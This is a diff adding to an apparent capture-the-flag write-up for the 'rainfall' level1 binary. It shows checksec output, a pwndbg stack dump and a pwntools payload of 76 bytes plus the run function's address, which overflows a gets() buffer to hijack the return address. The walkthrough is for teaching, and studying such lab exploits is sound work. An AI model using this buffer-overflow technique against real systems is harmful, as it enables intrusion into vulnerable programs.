@@ -1,3 +1,10 @@
+When we change to level1 user, we're greeted with:
+
+```shell
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      Symbols         FORTIFY Fortified       Fortifiable     FILE
+No RELRO        No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   69 Symbols        No    0               1               level1
+```
+
 We find another SUID executable, this time owned by level2.
 
 ```shell
@@ -53,4 +60,26 @@ void run(void)
 ```
 
 The ``gets`` function has a security vulnerability that lets us overflow the buffer. This allows us to overwrite the ``ret`` with the ``run`` function.
+
+![image](https://github.com/hennneh/rainfall/assets/50553280/e8daa585-338a-416d-83a6-d2a5ad1d3028)
+
+Through the decompiled code we found the address of the ``run`` function at ``0x08048444`` and because of ``No PIE`` we don't need to worry about the address changing
+
+```shell
+pwndbg> stack 50
+00:0000│ esp 0xffffcbe0 —▸ 0xffffcbf0 ◂— 'AAAA'
+[...]
+... ↓        3 skipped
+15:0054│     0xffffcc34 ◂— 0x70 /* 'p' */
+16:0058│ ebp 0xffffcc38 ◂— 0x0
+17:005c│     0xffffcc3c —▸ 0xf7da4295 (__libc_start_call_main+117) ◂— add esp, 0x10
+```
+
+As we can see on the stack of the program, our input is stored at ``0xffffcbf0`` and we need to overwrite address at ``0xffffcc3c`` to the run function address. So we need to fill up the buffer 76 chars to get to the ret address.
+
+```python
+p.sendline(b"A"*76 + p32(elf.sym.run))
+```
+
+So we wrote our payload using pwntools framework in python. The payload consists of 76 chars and the address of ``run`` function.
 
